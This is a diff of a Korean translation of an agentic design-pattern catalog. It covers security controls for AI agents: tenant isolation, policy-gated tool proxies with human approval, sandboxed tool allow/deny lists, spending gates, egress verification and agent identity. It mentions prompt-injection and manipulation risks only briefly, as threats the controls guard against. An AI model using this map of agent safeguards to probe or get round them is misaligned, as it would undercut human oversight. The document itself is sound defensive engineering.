+gateway가 요청을 인증하고 tenant id를 요청 context에 한 번 묶으며, 각 영역은 그 context에서 tenant를 읽고 모델은 절대 tenant를 제공하지 않음. Execution 영역은 tenant 세션마다 별도 microVM, container, 격리 runtime을 주고 /tmp, 마운트, 환경 변수, warm process 메모리를 공유하지 않으며 세션 후 runtime을 초기화하거나 삭제함. Retrieval·memory 영역은 tenant별 index나 namespace를 쓰거나 데이터 계층에서 필수 row-level tenant 조건을 넣음(tenant별 Durable Object도 가능). Cache 영역은 semantic response, tool result, prompt·KV cache의 모든 cache key에 tenant를 포함함. Credential·egress 영역은 tenant별 broker로 credential을 발급하고 tenant별 egress allowlist를 적용함. 도구 schema에는 모델이 설정할 tenant_id 파라미터를 두지 않음.
+
+### When to use
+
+- 하나의 에이전트 배포가 여러 고객이나 사업 부서를 지원하는 경우
+- 에이전트에 persistent memory, vector retrieval, semantic cache가 있는 경우
+- 에이전트가 읽는 문서, 프롬프트, 도구 출력을 tenant가 제공하는 경우
+- tenant 데이터가 tenant 경계를 넘지 못한다는 증거가 compliance에 필요한 경우
+
+### Avoid when
+
+- single-tenant 배포이거나, 모든 사용자가 하나의 신뢰 영역과 데이터 범위를 공유하는 경우
+- 에이전트가 다루는 모든 콘텐츠가 공개 콘텐츠인 경우
+- 호스팅 플랫폼이 이미 모든 상태 영역에 tenant별 강한 격리를 적용하는 경우
+
+### Trade-offs: Pros
+
+- 유출이나 injection이 한 tenant의 경계 안에 머묾
+- 상태 목록이 감사자에게 점검할 구체적 경계 목록을 제공함
+- 모델이 tenant를 제공하지 않으므로 prompt injection이 tenant를 바꿀 수 없음
+
+### Trade-offs: Cons
+
+- tenant별 runtime 비용이 더 들고 cold start가 지연을 추가함
+- tenant 범위 key로 cache hit rate가 낮아짐
+- tenant 간 학습 불가: 동의 없이는 pooled fine-tuning과 공유 few-shot 예시 사용 불가
+- 구성 요소가 늘고 각각 별도 tenant 테스트가 필요함
+
+---
+
+## Non-Custodial Spending Controls
+
+`non-custodial-spending-controls` · [View Original →](https://agentic-patterns.com/patterns/non-custodial-spending-controls/)
+
+> 에이전트와 트랜잭션 서명자 사이에 정책 계층을 두어 각 의도를 allowlist, 예산, rate limit에 맞춰 검사하고, 실패 시 차단(fail closed)하는 패턴.
+
+### Problem
+
+지갑 동작을 시작할 수 있는 AI 에이전트는 프롬프트 드리프트, 버그 있는 루프, 손상된 프롬프트 때문에 안전하지 않은 트랜잭션을 낼 수 있음. 지출 승인을 에이전트 프롬프트나 애플리케이션 로직 안에서 직접 처리하면 안전 제약을 쉽게 우회할 수 있음. 한 에이전트가 지갑 접근 권한을 갖고, 신뢰할 수 없는 콘텐츠를 읽고, 외부 네트워크 호출까지 할 수 있으면 위험이 커짐. 이때 prompt-injection 페이로드가 자금에 직접 닿는 경로가 생김.
+
+### Solution
+
+에이전트와 트랜잭션 서명 사이에 명시적인 정책 집행 계층을 넣음. 에이전트는 트랜잭션 의도를 제출하고, 정책 계층은 규칙에 맞춰 검증하며, 승인된 의도만 서명자에게 전달함. 이는 Policy-Gated Tool Proxy의 지갑 서명 사례로, 프록시 뒤의 보호 대상 도구 서버가 트랜잭션 서명자이고 정책 엔진이 지출 규칙을 표현함. 핵심: 에이전트는 직접 서명하지 않는 intent-first 흐름, 개인 키를 저장하거나 관리하지 않는 non-custodial 경계, 정책 검사를 쓸 수 없으면 승인을 거부하는 fail-closed 동작. 또한 서명 전 정책 평가와 별도의 승인/타이밍 검사를 두는 two-gate 제어를 씀. 정책 계층은 지갑 라이브러리를 감싸서 에이전트에게 투명하게 동작함.
+
+### When to use
+
+- 에이전트가 지갑 또는 결제 트랜잭션을 시작할 수 있는 경우
+- 지출 규칙이 프롬프트 로직에 의존하면 안 되는 경우
+- 모든 지출 결정에 감사 로그가 필요한 경우
+
+### Avoid when
+
+- 에이전트가 자금을 전혀 옮기지 않는 경우
+- 트랜잭션마다 추가 지연을 허용할 수 없는 경우
+
+### Trade-offs: Pros
+
+- 에이전트 런타임 오류로 서명 자격 증명을 직접 오용하는 일을 막음
+- 프롬프트 로직을 건드리지 않고 정책 변경 가능
+- 거버넌스와 사고 검토를 위한 명확한 감사 기록
+
+### Trade-offs: Cons
+
+- 트랜잭션마다 지연 추가
+- 정상 운영에 정책 서비스의 높은 가용성 필요
+- 정책을 잘못 설정하면 정당한 작업도 차단 가능
+- 프롬프트 내장 검사보다 운영 복잡도 증가
+
+---
+
+## One OS User per Agent
+
+`one-os-user-per-agent` · [View Original →](https://agentic-patterns.com/patterns/one-os-user-per-agent/)
+
+> 장기 실행 에이전트마다 자체 OS 사용자 계정과 템플릿 init 시스템 유닛을 부여해, 신원·감독·권한을 에이전트별 컨테이너가 아닌 호스트에서 얻는 방식.
+
+### Diagrams & Code
+
+```text
+# one template, N agents: systemctl enable --now myagent@researcher
+[Unit]
+Description=agent %i
+StartLimitIntervalSec=120
+StartLimitBurst=10
+
+[Service]
+# Identity derives from the instance name; collaboration uses a shared group.
+User=agent-%i
+Group=shared
+# Shared files need group-write permission as well as setgid directories.
+UMask=0002
+EnvironmentFile=-/etc/agents/common.env
+# Per-agent overlay; '-' means an absent file is tolerated.
+EnvironmentFile=-/etc/agents/%i.env
+ExecStart=/usr/local/bin/agent-start %i
+Restart=on-failure
+RestartSec=3
+# The launcher must use these codes for permanent faults.
+RestartPreventExitStatus=2 3
+
+[Install]
+WantedBy=multi-user.target
+```
+
+### Problem
+
+수주간 실행되며 하나의 작업 트리를 공유하고 서로의 파일을 수정하며 사람이 읽을 감사 기록을 남겨야 하는 장기 에이전트 무리는 일시적 작업 실행기와 다른 문제. 에이전트마다 컨테이너나 VM을 두는 반사적 선택은 이 형태에 잘 맞지 않음. 공유 작업 트리 때문에 격리 대부분이 bind mount로 다시 뚫리고, 호스트에 이미 있는 감독자 위에 두 번째 감독자가 추가되며, 작성자 식별에는 의도적인 uid 매핑과 감사 기록이 필요하고, 에이전트별 권한은 sudoers 한 줄이 아닌 별도 정책이 됨. 반면 호스트에는 이 요구를 지원하는, 모든 에이전트 프레임워크보다 오래된 신원 기본 요소가 이미 있음.
+
+### Solution
+
+OS 사용자 계정을 에이전트 신원의 단위로 삼음. 에이전트마다 useradd 하나, 인스턴스 이름에서 User=를 기계적으로 도출하는 템플릿 init 유닛(User=agent-%i) 하나, 협업 영역용 공유 그룹, 설정과 자격 증명을 위한 인스턴스별 EnvironmentFile 오버레이를 사용. 프로세스 신원은 커널이 강제하며, 작성자 식별은 OS 감사로 기록. 재시작 정책, backoff, crash-loop 방지, cgroup 계정은 init 시스템이 제공하고, RestartPreventExitStatus로 영구 오류를 한 번만 실패시킴(없을 때 바이너리 하나 누락으로 하루 9,563번 재시작). 공유 작업 트리는 그룹 소유·setgid로 협업하고 uid로 격리하며, 권한은 sudoers에서 에이전트별로 중개 CLI에 좁게 부여.
+
+### When to use
+
+- 여러 상주 에이전트가 하나의 호스트와 하나의 작업 트리를 공유하는 경우
+- 구별되는 프로세스 신원과 에이전트별 자원 계정이 필요한 경우
+- 같은 머신에서 에이전트마다 다른 권한 범위를 가져야 하는 경우
+
+### Avoid when
+
+- 에이전트가 작업당 하나씩 일시적으로 실행되고 상태를 공유하지 않는 경우
+- 워크로드가 신뢰할 수 없거나 적대적이어서 커널 수준 격리가 필요한 경우
+- 여러 머신에 걸쳐 수평 확장해야 하는 경우
+
+### Trade-offs: Pros
+
+- 빌드·배포·재빌드할 이미지가 없고 호스트의 실제 도구 체인 사용
+- 감독, 재시작, 로그 수집, cgroup 제한을 이미 실행 중인 init 시스템이 제공
+- 에이전트별 프로세스 신원과 계정 관리, OS 감사로 공유 파일 쓰기 기록 가능
+- 에이전트별 권한이 sudoers 한 줄이며 한 파일에서 검토 가능
+- 재부팅 후에도 유지되고 에이전트당 추가 비용은 uid 하나
+
+### Trade-offs: Cons
+
+- uid는 샌드박스가 아님: 같은 커널, 같은 네트워크 네임스페이스, 추가하지 않으면 syscall 필터링 없음. 적대적 에이전트에는 VM 사용
+- 공유 그룹은 설계상 누출: 그룹 읽기 가능 파일은 그룹 내 모든 에이전트가 읽을 수 있음
+- root 침해 시 전체 에이전트 무리가 영향받음
+- 호스트 종속: 한 머신을 넘는 확장 기능 없음
+- 사용자 간 쓰기에는 setgid, 상위 디렉터리 탐색 비트 등 전체 체인 구성이 필요
+
+---
+
+## Policy-Gated Tool Proxy
+
+`policy-gated-tool-proxy` · [View Original →](https://agentic-patterns.com/patterns/policy-gated-tool-proxy/)
+
+> 에이전트와 도구 서버 사이에 투명한 프록시를 두고, 모든 도구 호출을 전달 전에 policy engine으로 평가하며 모든 결정의 변경 불가능한 감사 기록을 남기는 패턴.
+
+### Diagrams & Code
+
+```mermaid
+sequenceDiagram
+    participant Agent
+    participant Proxy as Policy-Gated Proxy
+    participant Policy as Policy Engine
+    participant Human as Human (optional)
+    participant Tool as Tool Server
+
+    Agent->>Proxy: call_tool(name, args)
+    Proxy->>Policy: evaluate(tool, args, caller)
+    alt Allowed
+        Policy->>Proxy: ALLOW
+        Proxy->>Tool: forward call
+        Tool->>Proxy: result
+        Proxy->>Proxy: log(call, ALLOW, result)
+        Proxy->>Agent: result
+    else Denied
+        Policy->>Proxy: DENY(reason)
+        Proxy->>Proxy: log(call, DENY, reason)
+        Proxy->>Agent: error(policy_violation)
+    else Requires Approval
+        Policy->>Proxy: REQUIRE_APPROVAL
+        Proxy->>Human: approval request
+        Human->>Proxy: approve/reject
+        Proxy->>Proxy: log(call, APPROVAL_RESULT)
+        Proxy->>Tool: forward if approved
+        Tool->>Proxy: result
+        Proxy->>Agent: result or rejection
+    end
+```
+
+```yaml
+rules:
+  - match: { tool: "database_query", args.query: "DELETE *" }
+    action: deny
+    reason: "Bulk deletes require manual execution"
+
+  - match: { tool: "send_email", rate: "> 10/hour" }
+    action: deny
+    reason: "Email rate limit exceeded"
+
+  - match: { tool: "deploy_production" }
+    action: require_approval
+    channel: slack
+```
+
+### Problem
+
+AI 에이전트는 MCP 같은 프로토콜로 외부 도구(데이터베이스, API, 파일 시스템)를 호출함. 도구 서버에 접근하면 에이전트는 어떤 도구든 어떤 인자로든 호출 가능하고, 결정과 실행 사이에 강제 계층이 없음. 그 결과 접근 제어 부재(예: 읽기만 허용인데 production DB 삭제), 감사 기록 부재(어떤 에이전트가 어떤 인자로 무엇을 호출했는지 기록 없음), 정책 강제 부재(data residency, PII 처리, rate limit 같은 규정을 도구 호출 경계에서 강제 불가)라는 세 가지 공백이 생김.
+
+### Solution
+
+에이전트와 도구 서버 사이에 투명한 프록시를 둠. 프록시는 모든 도구 호출을 가로채 policy engine으로 평가하고, 전달·차단·사람 승인 흐름 중 하나로 처리하며, 모든 결정을 append-only 감사 기록에 남김. 프록시 계층은 양쪽에서 같은 프로토콜(예: MCP in, MCP out)을 써서 에이전트가 프록시임을 모름. Policy engine은 도구 이름, 인자 값, 호출자, 시간대, rate limit, 사용자 정의 조건으로 선언적 규칙을 평가함. 결정 결과는 allow, deny, require-approval(사람에게 전달), transform(전달 전 인자 수정). 감사 로그는 모든 호출·평가 결과·실행 결과를 기록하며, 위변조 확인을 위해 hash-chain 구성이 바람직함.
+
+### When to use
+
+- 에이전트마다 다른 도구 권한이 필요한 경우
+- 규제 환경에서 도구 호출의 감사 기록이 필요한 경우
+- 일부 도구 호출에 실행 전 사람 승인이 필요한 경우
+- 도구 호출이 MCP, REST, gRPC 같은 가로챌 수 있는 프로토콜을 거치는 경우
+
+### Avoid when
+
+- 거버넌스 규칙을 미리 정의할 수 없는 경우
+- 위반이 여러 도구 호출의 연속에서만 드러나는 경우
+- 모든 도구 호출에 추가되는 지연을 허용할 수 없는 경우
+
+### Trade-offs: Pros
+
+- 에이전트와 도구 서버 모두에 투명해 양쪽 코드 변경이 불필요
+- 정책이 에이전트 프롬프트에 묻히지 않고 선언적이며 감사 가능
+- hash-chain 감사 로그로 위변조 확인 가능한 규정 준수 기록 제공
+- 경계에서 rate limit, data residency, PII 규칙 강제 가능
+- 다른 패턴(human-in-the-loop, observability)과 조합 가능
+
+### Trade-offs: Cons
+
+- 모든 도구 호출에 지연 추가(정책 평가 + 로깅)
+- 도구와 요구사항 변화에 따라 정책 규칙 유지보수 필요
+- 사람 승인 흐름은 블로킹 대기와 가용성 의존을 유발
+- 여러 도구 호출에 걸친 정책 위반은 탐지 불가(상위 수준 오케스트레이션 필요)
+- 프록시가 앞단에 둔 도구 서버만큼 높은 가용성 필요
+
+---
+
+## Sandboxed Tool Authorization
+
+`sandboxed-tool-authorization` · [View Original →](https://agentic-patterns.com/patterns/sandboxed-tool-authorization/)
+
+> deny 우선 allow/deny 패턴, profile 프리셋, 부모 제한을 상속하는 subagent 정책으로 에이전트의 도구를 걸러내는 패턴.
+
+### Diagrams & Code
+
+```typescript
+type CompiledPattern =
+  | { kind: "all" }
+  | { kind: "exact"; value: string }
+  | { kind: "regex"; value: RegExp };
+
+function compilePattern(pattern: string): CompiledPattern {
+  const normalized = normalizeToolName(pattern);
+  if (!normalized) return { kind: "exact", value: "" };
+  if (normalized === "*") return { kind: "all" };
+  if (!normalized.includes("*")) return { kind: "exact", value: normalized };
+  const escaped = normalized.replace(/[.*+?^${}()|[\]\\]/g, "\\$&"); // "fs:*" -> /^fs:.*$/
+  return { kind: "regex", value: new RegExp(`^${escaped.replaceAll("\\*", ".*")}$`) };
+}
+
+function matchesAny(name: string, patterns: CompiledPattern[]): boolean {
+  const normalized = normalizeToolName(name);
+  return patterns.some((pattern) =>
+    pattern.kind === "all" ||
+    (pattern.kind === "exact" && normalized === pattern.value) ||
+    (pattern.kind === "regex" && pattern.value.test(normalized)));
+}
+
+function makeToolPolicyMatcher(policy: ToolPolicy) {
+  const deny = compilePatterns(policy.deny);
+  const allow = compilePatterns(policy.allow);
+  return (name: string) => {
+    if (matchesAny(name, deny)) return false;          // Deny takes precedence
+    if (allow.length === 0) return true;               // Empty allow = allow all
+    return matchesAny(name, allow) ||                  // Explicit allow required
+      (normalizeToolName(name) === "apply_patch" && matchesAny("exec", allow));
+  };
+}
+```
+
+```typescript
+const TOOL_PROFILES = {
+  minimal:   { allow: ["session_status"] },                      // Bare minimum
+  coding:    { allow: ["group:fs", "group:runtime", "group:sessions", "group:memory", "image"] },
+  messaging: { allow: ["group:messaging", "sessions_list", "sessions_history", "sessions_send", "session_status"] },
+  full:      {},                                                  // Empty policy = allow all
+};
+
+const TOOL_GROUPS = {
+  "group:fs":       ["read", "write", "edit", "apply_patch"],
+  "group:runtime":  ["exec", "process"],
+  "group:sessions": ["sessions_list", "sessions_history", "sessions_send", "sessions_spawn"],
+  "group:memory":   ["memory_search", "memory_get"],
+  "group:web":      ["web_search", "web_fetch"],
+  "group:openclaw": ["browser", "canvas", "nodes", "cron", "message", "gateway" /* ... */],
+};
+```
+
+```typescript
+type DelegatedToolPolicy = {
+  requesterSessionKey: string;
+  targetAgentId: string;
+  inheritedToolDenylist?: string[];   // Denies inherited from the requester
+  delegatedToolDenyFloor?: {          // Prepared by the host before flattening;
+    policyAgentId: string;            // never accepted from tool arguments
+    deny: string[];
+  };
+  requesterToolDenylist?: string[];   // Immediate requester snapshot
+};
+
+// Effective deny set = floor ∪ inherited denylist ∪ requester snapshot.
+// Delegation can only narrow the parent surface, never widen it. The floor
+// keeps earlier revocations in force even if the requester config changes mid-run.
+```
+
+### Problem
+
+도구 권한 부여에는 유연성과 보안이 모두 필요함. 정적 allowlist는 여러 환경(허용적인 개발 대 제한적인 운영), 다른 에이전트 역할(코딩 에이전트는 filesystem 접근 필요, 메시징 에이전트는 불필요), 계층적 위임(subagent가 부모 제한을 상속하고 제약을 더함), plugin 생태계(외부 도구의 동적 포함)에서 확장되지 않음. 에이전트에는 패턴 매칭, deny 우선, opt-in 제한, 계층적 상속을 지원하는 정책 시스템이 필요함.
+
+### Solution
+
+deny 우선과 상속을 갖춘 패턴 기반 정책. 이 방식은 LLM을 실시간 컨트롤러가 아닌 명령 디코더로 보고, 실행 전 도구 파라미터를 엄격한 schema로 검증하며, 도구 출력이 추가 검증 없이 selector 프롬프트에 다시 들어가지 않게 하는 학술적 Action Selector 패턴(Beurer-Kellner et al., 2025)과 맞음. 패턴은 정확 일치(`exec`), wildcard(`fs:*`), 부분 문자열(`*test*`)을 지원하고, 빈 allow 목록은 모든 도구를 허용함(제한은 opt-in). deny 목록을 먼저 평가하며, 일치하는 deny 패턴은 allow 목록과 무관하게 도구를 막음. 일부 도구는 관련 권한을 암묵적으로 부여함(`exec`가 `apply_patch` 허용). 위임된 subagent 세션은 요청자의 denylist를 상속하고 제한을 더하며, 캡처된 deny floor는 요청자 설정 변경 후에도 유지됨. 미리 정의한 profile(`minimal`, `coding`, `messaging`, `full`)로 빠르게 설정함.
+
+### When to use
+
+- 역할이 다른 에이전트마다 다른 도구 접근이 필요한 경우
+- subagent가 부모보다 더 엄격한 권한을 받아야 하는 경우
+- plugin 도구가 allowlist를 직접 고치지 않고 정책에 들어가야 하는 경우
+- 개발 환경과 운영 환경에 다른 권한이 필요한 경우
+
+### Avoid when
+
+- 작고 고정된 도구 세트를 쓰는 단일 에이전트
+- 많은 에이전트별 정책을 감사할 수 없는 팀
+
+### Trade-offs: Pros
+
+- 유연한 패턴: wildcard와 group으로 큰 도구 세트에 간결한 정책 작성
+- 우선순위에 의한 보안: allow 규칙이 deny 규칙을 우회할 수 없고, opt-in allowlist로 필요 시 기본 노출 범위 축소
+- 계층적 제어: 부모 정책 변경 없이 subagent를 더 제한 가능
+- Profile 프리셋: 흔한 에이전트 유형(coding, messaging)용 사전 설정 정책
+- Plugin 지원: 동적 탐색으로 tool group에 plugin 도구 포함 가능
+
+### Trade-offs: Cons
+
+- 패턴 복잡성: regex 같은 패턴이 혼란을 주고, 문법 오류가 의도치 않은 접근을 허용할 수 있음
+- 정책 폭증: 정책이 다른 많은 에이전트는 관리와 감사가 어려움
+- 평가 순서: deny-before-allow 우선순위를 일관되게 적용해야 하며, 버그는 곧 보안 문제
+- 관련 도구의 모호함: 어떤 도구가 '관련'인지(`exec`에서 `apply_patch`)는 판단의 문제이며 모든 경우를 다루지 못할 수 있음
+
+---
+
+## Soulbound Identity Verification
+
+`soulbound-identity-verification` · [View Original →](https://agentic-patterns.com/patterns/soulbound-identity-verification/)
+
+> 에이전트 identity를 commit된 state hash가 있는 양도 불가 credential에 묶고, 서명된 state 변경을 기록해 verifier가 연속성을 확인하게 함.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    A[Agent State] --> B[Normalize + Hash]
+    B --> C[Non-transferable Identity Credential]
+    C --> D[Verifier Checks Credential]
+    E[Agent B] --> F[Verify Hash + Chronicle]
+    F --> G[Trust Decision]
+```
+
+### Problem
+
+자율 에이전트가 네트워크를 넘어 상호작용하면 identity 확인과 prompt/operator drift 탐지가 어려움. 지속적인 identity와 변경 불가 변경 이력이 없으면 에이전트가 다른 에이전트를 사칭하거나 승인된 설정에서 조용히 벗어날 수 있음. 표준화는 초기 단계임. ERC-8004("Trustless Agents", 2025년 8월부터 Draft)가 에이전트용 on-chain identity, reputation, validation registry를 제안하지만, 널리 배포된 중립 표준은 아직 없음.
+
+### Solution
+
+에이전트 identity와 변경 가능한 metadata를 양도 불가 credential에 묶고, identity 관련 state 전환을 변조 방지 log에 기록함. 1) 정규화한 system prompt/state의 안정적 hash를 계산해 등록 시 commit함. 2) 양도 불가 identity credential(예: SBT 형태 token)을 발급함. 3) 의미 있는 변경(prompt 업데이트, operator 변경, policy 업데이트)을 서명된 event로 기록함. 4) verifier가 출력을 신뢰하기 전에 credential 유효성과 state 연속성을 모두 확인하게 함.
+
+### When to use
+
+- 네트워크나 조직을 넘어 다른 에이전트에게 작업을 위임할 때
+- 에이전트 marketplace에서 사칭을 탐지해야 할 때
+- compliance가 감사 가능한 에이전트 state 연속성을 요구할 때
+
+### Avoid when
+
+- 외부 registry나 append-only log 인프라가 없을 때
+- state 무결성보다 에이전트 동작의 의미적 정확성이 더 중요할 때
+
+### Trade-offs: Pros
+
+- 양도 불가성으로 credential 위임과 탈취 방지
+- 변조 방지 logging으로 감사 가능한 state 이력 제공
+- identity 공개 없이 검증 가능
+
+### Trade-offs: Cons
+
+- 외부 registry와 append-only log 인프라 필요
+- hash commit은 state 무결성만 검증하고 의미적 정확성은 검증하지 못함
+- credential 발급/교체의 운영 부담
+- 표준이 아직 draft이고 채택이 검증되지 않음
+
+---
+
+## Transitive Vouch-Chain Trust
+
+`transitive-vouch-chain-trust` · [View Original →](https://agentic-patterns.com/patterns/transitive-vouch-chain-trust/)
+
+> 에이전트 간 서명된 vouch 그래프를 만들고, 신뢰하는 에이전트까지 이어지는 체인으로 모르는 에이전트의 신뢰도를 도출함. hop마다 신뢰도가 감소함.
+
+### Diagrams & Code
+
+```text
+Agent A (trusted by C)
+  │
+  ├── vouches for B (signed, timestamped)
+  │     │
+  │     └── B can now present this chain to C
+  │           C verifies: A's signature valid? A trusted? → B gets derived trust
+  │
+  └── vouches for D
+        │
+        └── D vouches for E
+              E is 3 hops from C → lower trust score
+```
+
+```mermaid
+graph LR
+    C[Verifier C] -->|trusts| A[Agent A]
+    A -->|vouches for| B[Agent B]
+    A -->|vouches for| D[Agent D]
+    D -->|vouches for| E[Agent E]
+    C -.->|derived trust: high| B
+    C -.->|derived trust: low| E
+```
+
+```javascript
+function trust_score(verifier, target, graph, decay=0.7):
+    if verifier == target: return 1.0
+    paths = find_all_paths(graph, verifier, target, max_depth=5)
+    if not paths: return 0.0
+    // Take the highest-trust path
+    best = 0.0
+    for path in paths:
+        score = 1.0
+        for hop in path:
+            verify_signature(hop.vouch)  // cryptographic check
+            score *= decay
+        best = max(best, score)
+    return best
+```
+
+### Problem
+
+중앙 기관 없이 자율 에이전트가 상호작용하면 신뢰 판단은 완전히 신뢰하거나 전혀 신뢰하지 않는 이분법이 됨. 간접 관계에서 부분적이고 근거 기반의 신뢰를 도출하는 방법이 없음. 중앙 registry는 단일 장애점이 되고, 자기 주장 identity는 검증이 없으며, 이분법 web-of-trust(PGP 모델)는 키 유효성만 답하고 역량이나 의도의 신뢰 정도는 답하지 못함. 검증된 관계를 따라 전파되고, 거리에 따라 감소하며, 처음부터 끝까지 감사 가능한 신뢰 네트워크가 필요함.
+
+### Solution
+
+각 edge가 한 에이전트가 다른 에이전트에 대해 암호 서명한 증명인 방향성 서명 vouch 그래프를 구현함. 신뢰는 체인을 따라 전이적으로 전파되고, hop마다 설정 가능한 decay가 적용됨. 각 에이전트는 keypair(예: Ed25519)를 갖고 공개키에서 탈중앙 식별자를 도출함. vouch는 A가 B를 신뢰한다는 서명된 진술이며, 범위를 지정할 수 있음(예: 코드 리뷰 한정). C가 모르는 B를 만나면 C→A→B 체인을 추적해 체인 길이에 따라 감소하는 파생 신뢰 점수를 부여하고, 서명된 revocation 진술로 vouch를 철회하면 해당 edge가 즉시 끊김. PGP web of trust와 달리 vouch 체인은 의미적 가중치와 범위별 신뢰를 담고, 사람의 수동 검토가 아닌 에이전트의 자동 검증을 위해 설계됨.
+
+### When to use
+
+- 서로 다른 운영자의 에이전트가 중앙 기관 없이 협업해야 할 때
+- 처음 보는 에이전트를 얼마나 신뢰할지 정해야 할 때
+- 각 에이전트가 안정적인 암호 keypair를 보유할 수 있을 때
+
+### Avoid when
+
+- 신뢰할 수 있는 중앙 registry가 이미 모든 에이전트를 다룰 때
+- 새 에이전트가 vouch 없이 즉시 신뢰가 필요할 때(cold start)
+- identity 생성 비용이 낮아 Sybil 공격 위험이 있을 때
+
+### Trade-offs: Pros
+
+- 중앙 기관 불필요, 신뢰가 네트워크에서 형성됨
+- 감사 가능, 모든 신뢰 판단을 체인으로 역추적 가능
+- 점진적 저하, 노드 하나를 잃어도 그 체인에 의존한 에이전트만 영향받음
+- 다른 신뢰 신호(reputation 점수, 행동 이력 등)와 조합 가능
+
+### Trade-offs: Cons
+
+- Cold-start 문제, 새 에이전트는 vouch가 없어 파생 신뢰가 0
+- Sybil 취약성, 공격자가 다수 identity를 만들어 서로 vouch 가능(identity 비용이나 proof-of-work로 완화)
+- 그래프 탐색 비용이 네트워크 크기에 따라 증가(caching과 max-depth 제한으로 완화)
+- Trust decay 파라미터가 주관적이고 애플리케이션에 따라 다름
+
+---
+
+## Zero-Knowledge Verified Agent Egress
+
+`zero-knowledge-verified-agent-egress` · [View Original →](https://agentic-patterns.com/patterns/zero-knowledge-verified-agent-egress/)
+
+> 모든 outbound HTTP 또는 MCP 호출을 가로채서, 호출의 주장을 비공개 source of truth와 zero-knowledge proof로 검증하고, 실패한 호출은 차단함.
+
+### Diagrams & Code
+
+```javascript
+on_outbound_request(req):
+    proof = prove_against_source_of_truth(req.claims)   # zero-knowledge
+    if not verify(proof):        return BLOCK
+    if req.endpoint not in allow_list:  return BLOCK
+    log(req, proof)
+    return ALLOW
+```
+
+### Problem
+
+agent가 속아서 네트워크 계층에서는 정상으로 보이지만 거짓 주장을 담은 outbound 요청을 보낼 수 있음. 예: 잘못된 수신자에게 결제, 변조된 파라미터의 API 호출, 사용자가 승인한 것과 다른 인자의 tool 호출. domain allow-list나 egress firewall은 목적지가 허용되면 호출을 통과시키고, 요청 내용이 참인지는 확인하지 않음. 규제 대상이나 고가치 flow에서는 각 outbound 호출이 나가기 전에 신뢰할 수 있는 source of truth와 맞는지 증명해야 하고, 이때 source of truth를 agent나 목적지에 노출하면 안 됨.
+
+### Solution
+
+모든 outbound 요청 앞에 검증 계층을 둠. 1) Intercept: agent가 쓰는 HTTP 라이브러리와 MCP tool 호출에 hook을 걸어 모든 outbound 요청이 이 계층을 지나게 함. 2) Verify: 요청의 주장을 source of truth와 대조하고, 일치함을 zero-knowledge proof로 만듦. proof는 source of truth를 가진 backend에서 실행되므로 agent와 목적지 모두 그 데이터를 보지 못함. 3) Enforce: proof가 검증되지 않거나 신뢰 allow-list에 없는 endpoint면 차단하고, 모든 outbound 호출을 audit용으로 기록함. Egress Lockdown이 데이터를 어디로 보내는지 통제한다면, 이 패턴은 보내는 내용이 참인지 검증함.
+
+### When to use
+
+- agent가 결제 같은 고가치 outbound 호출을 함
+- domain allow-list가 놓치는 tool 인자 변조가 위협임
+- source of truth를 agent와 목적지 모두에게 숨겨야 함
+
+### Avoid when
+
+- agent가 결과가 따르는 outbound 호출을 하지 않음
+- 호출마다 생기는 proof 지연을 받아들일 수 없음
+- flow별 source of truth를 정의하고 유지할 사람이 없음
+
+### Trade-offs: Pros
+
+- 네트워크 allow-list가 놓치는, 참처럼 보이는 거짓 요청을 잡음
+- zero-knowledge proof로 source of truth를 비공개로 유지함
+- HTTP와 MCP hook으로 framework에 무관하게 동작함
+- 모든 호출을 기록함
+
+### Trade-offs: Cons
+
+- proof 생성이 호출마다 지연을 더함
+- 검증이 완전 오프라인이 아니라 backend에 의존함
+- flow별 source of truth를 누군가 정의하고 유지해야 함
+
+---
+
+## Zero-Trust Agent Mesh
+
+`zero-trust-agent-mesh` · [View Original →](https://agentic-patterns.com/patterns/zero-trust-agent-mesh/)
+
+> 각 agent에 암호학적 identity를 주고, 모든 agent 간 요청에서 identity, 서명된 delegation token, chain depth를 검증함.
+
+### Diagrams & Code
+
+```mermaid
+sequenceDiagram
+    participant A as Agent A
+    participant M as Trust Verifier
+    participant B as Agent B
+    A->>M: Register key / identity
+    B->>M: Register key / identity
+    A->>B: Challenge nonce
+    B->>A: Signed challenge response
+    A->>A: Verify response
+    A->>B: Delegation token (scoped + TTL)
+    B->>M: Present chain for approval
+    M->>M: Verify signature + chain depth
+```
+
+### Problem
+
+multi-agent 시스템에서 신뢰 경계는 흔히 암묵적임. agent는 검증 가능한 identity 없이 관례에 따라 통신하고, delegation chain은 audit하기 어려움. 그래서 사칭, 권한 혼동, 검증 불가능한 작업 위임이 생김.
+
+### Solution
+
+agent 간 통신에 zero-trust 원칙을 적용함. agent identity는 agent별 Ed25519 key pair로 암호학적으로 주장함(빠른 서명, 64-byte 크기). 상호 trust handshake로 요청을 받기 전에 identity를 확인하고, delegation token에 서명된 scope, TTL, 상위 권한을 담음. bounded delegation으로 chain depth와 피해 범위를 제한함. 모든 요청은 identity, 권한, delegation 계보가 검증될 때까지 신뢰하지 않는 호출로 다루고, 정책은 경계만이 아니라 hop마다 적용하며, 검증 결과를 audit event로 기록함. 이로써 agent 협업이 관례 기반 채널에서 추적 가능한 authorization graph로 바뀜.
+
+### When to use
+
+- agent끼리 작업을 위임하는 multi-agent 시스템
+- agent 사칭이나 권한 혼동 위험이 있음
+- delegation chain을 audit할 수 있어야 함
+
+### Avoid when
+
+- agent 간 호출이 없는 단일 agent
+- 팀이 key rotation과 revocation을 운영할 수 없음
+
+### Trade-offs: Pros
+
+- agent 사칭과 권한 혼동을 막음
+- delegation chain을 추적하고 audit할 수 있음
+- hop마다 정책을 적용함
+
+### Trade-offs: Cons
+
+- key 관리와 검증을 위한 지연과 추가 구성 요소가 생김
+- key rotation과 revocation에 대한 보안 운영 규율이 필요함
+- trust scoring과 정책 튜닝이 governance 부담을 더함
+- 기존 agent framework에 adapter 연결 코드가 필요함
+
 # Tool Use & Environment (도구 사용 & 환경)
 
-패턴 19개
+패턴 29개
 
 ---
 
@@ -6510,9 +13309,868 @@ class VisualAIAgent:
 
 ---
 
+---
+
+## Agent-First Tool Discovery
+
+`agent-first-tool-discovery` · [View Original →](https://agentic-patterns.com/patterns/agent-first-tool-discovery/)
+
+> MCP registry, A2A card, OpenAPI spec, 자체 디렉터리의 tool과 agent를 하나의 정규화된 검색 화면으로 색인하고, agent에 의미 있는 신호로 순위를 매김.
+
+### Diagrams & Code
+
+```javascript
+agent_needs("calendar integration")
+  → query tool_discovery_index("calendar API", filters={protocol: "mcp"})
+  → receive [{name: "cal-service", url: "...", auth: "api_key", mcp_verified: true, score: 92}]
